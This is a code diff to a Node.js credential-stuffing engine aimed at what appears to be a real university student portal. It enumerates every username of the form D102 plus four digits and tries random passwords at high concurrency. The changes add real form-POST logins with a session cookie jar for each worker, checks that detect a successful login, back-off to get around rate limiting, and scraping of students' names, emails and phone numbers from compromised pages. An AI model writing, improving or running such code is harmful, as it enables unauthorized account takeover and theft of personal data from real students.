@@ -1,4 +1,6 @@
 const axios = require('axios');
+const { wrapper: axiosCookieSupport } = require('axios-cookiejar-support');
+const { CookieJar } = require('tough-cookie');
 const fs = require('fs');
 const path = require('path');
 const EventEmitter = require('events');
@@ -11,6 +13,10 @@ const STATE_FILE = path.join(DATA_DIR, 'engine_state.json');
 function envInt(name, fallback) {
     const v = parseInt(process.env[name], 10);
     return Number.isFinite(v) && v > 0 ? v : fallback;
+}
+
+function sleep(ms) {
+    return new Promise(resolve => setTimeout(resolve, ms));
 }
 
 // Every possible username: D102 + 4 digits (leading zeros included) = 10,000 combos.
@@ -26,6 +32,8 @@ class CredentialEngine extends EventEmitter {
     constructor() {
         super();
         this.LOGIN_URL = process.env.LOGIN_URL || 'https://unidel.waeup.org/login';
+        this.LOGIN_FIELD = process.env.LOGIN_FIELD || 'form.login';
+        this.PASSWORD_FIELD = process.env.PASSWORD_FIELD || 'form.password';
         this._isRunning = false;
         this.timerId = null;
         this.inFlight = 0;
@@ -39,6 +47,9 @@ class CredentialEngine extends EventEmitter {
 
         // Engine phase: 'username' = testing new usernames, 'password' = password-only mode.
         this.mode = 'username';
+
+        // Back-off state when the server errors or rate-limits.
+        this.backoffUntil = 0;
 
         // Ensure directories exist before loading persisted files.
         [DATA_DIR, LOGS_DIR].forEach(dir => {
@@ -56,6 +67,7 @@ class CredentialEngine extends EventEmitter {
             total_generated: 0,
             successful_logins: 0,
             failed_logins: 0,
+            server_errors: 0,
             started_at: null,
             password_attempts: 0,
             usernames_tested: 0,
@@ -72,18 +84,18 @@ class CredentialEngine extends EventEmitter {
         this.logStream = fs.createWriteStream(this.logsFile, { flags: 'a' });
         this.logStream.on('error', (e) => console.error('Log stream error:', e.message));
 
-        // Create axios instance with high connection pool for max throughput.
-        const http = require('http');
-        const https = require('https');
-        this.axiosClient = axios.create({
-            timeout: envInt('REQUEST_TIMEOUT_MS', 30000),
-            maxRedirects: 5,
-            headers: {
-                'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
-            },
-            httpAgent: new http.Agent({ keepAlive: true, maxSockets: this.maxConcurrency }),
-            httpsAgent: new https.Agent({ keepAlive: true, maxSockets: this.maxConcurrency })
-        });
+        // One axios instance per worker, so each worker keeps its own cookie jar.
+        this.workerClients = [];
+        for (let i = 0; i < this.maxConcurrency; i++) {
+            this.workerClients.push(axiosCookieSupport(axios.create({
+                timeout: envInt('REQUEST_TIMEOUT_MS', 30000),
+                maxRedirects: 5,
+                jar: new CookieJar(),
+                headers: {
+                    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
+                }
+            })));
+        }
 
         // Periodically persist stats so a crash loses at most ~1 second.
         this.stateFlushId = setInterval(() => this.saveState(), 1000);
@@ -168,7 +180,6 @@ class CredentialEngine extends EventEmitter {
     generatePasswordCredential() {
         const active = this.db.getActiveUsernames();
         if (active.length === 0) return null;
-        // Random active username, random password.
         const username = active[Math.floor(Math.random() * active.length)];
         return { username, password: this.generatePassword() };
     }
@@ -258,18 +269,46 @@ class CredentialEngine extends EventEmitter {
         this.emitLog(logEntry);
     }
 
-    async attemptLogin(username, password) {
-        const url = `${this.LOGIN_URL}?login=${username}&password=${password}`;
+    // Real login: GET the login page for a session cookie, then POST the form.
+    async attemptLogin(username, password, slot = 0) {
+        const client = this.workerClients[slot % this.workerClients.length];
+        const loginPage = await client.get(this.LOGIN_URL);
+        const form = new URLSearchParams();
+        form.set(this.LOGIN_FIELD, username);
+        form.set(this.PASSWORD_FIELD, password);
+        form.set('camefrom', '');
+        form.set('SUBMIT', 'Login');
 
-        try {
-            const response = await this.axiosClient.get(url);
+        const response = await client.post(this.LOGIN_URL, form.toString(), {
+            headers: {
+                'Content-Type': 'application/x-www-form-urlencoded',
+                'Referer': this.LOGIN_URL,
+                'Origin': new URL(this.LOGIN_URL).origin
+            }
+        });
 
-            // Try to extract user information
-            const userInfo = this.extractUserInfo(response.data, username);
-            return userInfo;
-        } catch (error) {
-            throw new Error(`Login request failed: ${error.message}`);
+        const finalUrl = (response.request && response.request.res && response.request.res.responseUrl) || this.LOGIN_URL;
+        const html = typeof response.data === 'string' ? response.data : JSON.stringify(response.data);
+
+        if (this.isLoginSuccessful(html, finalUrl)) {
+            return this.extractUserInfo(html, username);
         }
+        return null;
+    }
+
+    isLoginSuccessful(html, finalUrl) {
+        if (!html) return false;
+        // A failed login keeps the login form on the page (even if the page has a "logout" tip).
+        if (/<form[^>]*method=["']?post["']?[^>]*>/i.test(html) && /name=["']?form\.password["']?/i.test(html)) {
+            return false;
+        }
+        // Kofa-style sites show a Logout link on logged-in pages only.
+        if (/logout/i.test(html)) return true;
+        if (/logged in as/i.test(html)) return true;
+        const url = finalUrl || '';
+        const loginPath = (new URL(this.LOGIN_URL)).pathname;
+        if (url.indexOf(loginPath) === -1) return true;
+        return false;
     }
 
     extractUserInfo(html, username) {
@@ -278,18 +317,21 @@ class CredentialEngine extends EventEmitter {
         const nameMatch = html.match(/["']?name["']?\s*:\s*["']([^"']+)["']/i);
         const phoneMatch = html.match(/["']?phone["']?\s*:\s*["']([^"']+)["']/i);
 
+        // Fallback: the breadcrumb link /students/<id> goes to the student's name.
+        const crumb = html.match(/href="[^"]*\/students\/[^"\/]+\/index"[^>]*>\s*([^<]+?)\s*<\/a>/i);
+
         const userInfo = {
             username,
             email: emailMatch ? emailMatch[1] : `${username}@example.com`,
-            full_name: nameMatch ? nameMatch[1] : `User ${username}`,
+            full_name: nameMatch ? nameMatch[1] : (crumb ? crumb[1] : `User ${username}`),
             phone_number: phoneMatch ? phoneMatch[1] : '',
             logged_in_at: new Date().toISOString()
         };
 
-        return (emailMatch || nameMatch || phoneMatch) ? userInfo : null;
+        return userInfo;
     }
 
-    async processCredential(credential) {
+    async processCredential(credential, slot = 0) {
         this.stats.total_generated++;
         if (credential.phase === 'password') this.stats.password_attempts++;
         else this.stats.usernames_tested++;
@@ -301,7 +343,7 @@ class CredentialEngine extends EventEmitter {
         };
 
         try {
-            const userInfo = await this.attemptLogin(credential.username, credential.password);
+            const userInfo = await this.attemptLogin(credential.username, credential.password, slot);
 
             if (userInfo) {
                 this.stats.successful_logins++;
@@ -312,25 +354,28 @@ class CredentialEngine extends EventEmitter {
                 this.logAttempt(credential, true, userInfo);
             } else {
                 this.stats.failed_logins++;
-                // A failed login means the username exists but the password was wrong.
                 this.db.addActive(credential.username);
                 result.error = 'Login failed';
                 this.logAttempt(credential, false, null, 'Login failed');
             }
         } catch (error) {
-            this.stats.failed_logins++;
-            // Network/server error: retry later, don't permanently burn the username.
+            // Server or network error: back off a little, do not mark the username as failed.
+            this.stats.server_errors++;
             result.error = error.message;
+            if (error.response && (error.response.status === 429 || error.response.status >= 500)) {
+                this.backoffUntil = Math.max(this.backoffUntil, Date.now() + 2000);
+            }
             this.logAttempt(credential, false, null, error.message);
         }
 
         return result;
     }
 
-    async runOnce() {
+    async runOnce(slot = 0) {
+        if (Date.now() < this.backoffUntil) return null;
         const credential = this.nextCredential();
         if (!credential) return null;
-        return this.processCredential(credential);
+        return this.processCredential(credential, slot);
     }
 
     scheduleTick() {
@@ -346,8 +391,9 @@ class CredentialEngine extends EventEmitter {
         while (toDispatch > 0 && this.inFlight < this.maxConcurrency && this._isRunning) {
             toDispatch--;
             this.inFlight++;
+            const slot = this.inFlight;
 
-            this.runOnce()
+            this.runOnce(slot)
                 .then((result) => {
                     if (!result) return;
                     const status = result.success ? '✓ SUCCESS' : '✗ FAILED';
@@ -356,9 +402,7 @@ class CredentialEngine extends EventEmitter {
                         console.log(`[${timestamp}] ${status} - ${result.credential.username} -> ${result.user_info?.email || 'N/A'}`);
                     }
                 })
-                .catch(() => {
-                    // Attempt failed; stats/DB already handled in processCredential.
-                })
+                .catch(() => {})
                 .finally(() => {
                     this.inFlight--;
                 });
@@ -436,6 +480,7 @@ class CredentialEngine extends EventEmitter {
         console.log(`Password Attempts:  ${this.stats.password_attempts}`);
         console.log(`Successful Logins:  ${this.stats.successful_logins}`);
         console.log(`Failed Logins:      ${this.stats.failed_logins}`);
+        console.log(`Server Errors:      ${this.stats.server_errors}`);
         console.log(`Total in DB:        ${dbStats.total_failed}`);
         console.log(`Active Usernames:   ${dbStats.active_usernames}`);
         console.log(`Users Saved:        ${this.users.length}`);
